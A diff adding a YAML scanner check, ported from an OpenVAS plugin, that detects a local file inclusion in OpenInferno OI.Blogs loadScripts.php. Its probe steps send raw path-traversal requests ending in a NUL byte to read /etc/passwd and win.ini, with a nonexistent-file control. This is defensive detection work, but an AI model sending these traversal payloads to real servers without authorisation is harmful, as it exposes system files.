@@ -1,0 +1,128 @@
+# OpenInferno OI.Blogs loadScripts.php local file inclusion (no CVE)
+#
+# sources/javascript/loadScripts.php of OpenInferno OI.Blogs includes the file named in the scripts parameter; a
+# traversal ending in a NUL byte reads arbitrary files.
+#
+# Detection (QoD 75), under the web root, /blog and /oi:
+#   1. index.php must carry the "Powered By OI.Blog" / "Powered By OpenInferno" footer.
+#   2. The traversal request for etc/passwd (or windows/win.ini) returns the file (the NVT's check).
+#   3. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not reported.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the ../ sequence.
+#
+# Ported from OpenVAS/Greenbone NASL 2010/OpenInferno_38402.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.100508); improvement: nonexistent-file control.
+uid: c47e9b02-3d6a-4f81-b5c9-1a8e07d3f652
+name: "OpenInferno OI.Blogs loadScripts.php local file inclusion"
+description: |
+  loadScripts.php of OpenInferno OI.Blogs includes the file named in its scripts parameter without sanitising it, so
+  a traversal sequence ending in a NUL byte reads local files.
+
+  This check first recognises the blog from the "Powered By OI.Blog" or "Powered By OpenInferno" footer of index.php
+  under the web root, /blog and /oi, then requests loadScripts.php with a traversal to /etc/passwd or windows/win.ini
+  and reports the blog when the reply holds the file. The same request for a file that cannot exist must not return
+  one. The requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [oi-blogs, openinferno, lfi, php, traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=openinferno"
+  # OpenVAS/Greenbone NASL 2010/OpenInferno_38402.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/blog", "/oi"]
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-front
+    action: set_var
+    var_name: front
+    var_value: {status: 0, body: ""}
+
+  - id: fetch-front
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: front
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(front.body) == "string" { front.body } else { "" };
+      #{ ok: front.status == 200 && ereg("(?i)Powered By (OI\\.Blog|OpenInferno)", b) }
+    store_as: gt
+
+  - id: probe-passwd
+    action: tcp_connect
+    condition: "gt.ok"
+    port: "{{port}}"
+    send: "GET {{dir}}/sources/javascript/loadScripts.php?scripts=/../../../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: probe-winini
+    action: tcp_connect
+    condition: "gt.ok"
+    port: "{{port}}"
+    send: "GET {{dir}}/sources/javascript/loadScripts.php?scripts=/../../../../../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'gt.ok && (pw.connected || wi.connected)'
+    send: "GET {{dir}}/sources/javascript/loadScripts.php?scripts=/../../../../../../../../../../../../../../../etc/{{g.ctl}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", w);
+      let bad = ereg("root:.*:0:[01]:", c) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "OpenInferno OI.Blogs loadScripts.php local file inclusion"
+        description: "loadScripts.php returned a local file for a traversal in the scripts parameter, while the same request for a file that does not exist did not."
+        remediation: "Upgrade OI.Blogs or remove loadScripts.php."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/sources/javascript/loadScripts.php with a traversal in scripts returned a local file"
+      stop: true
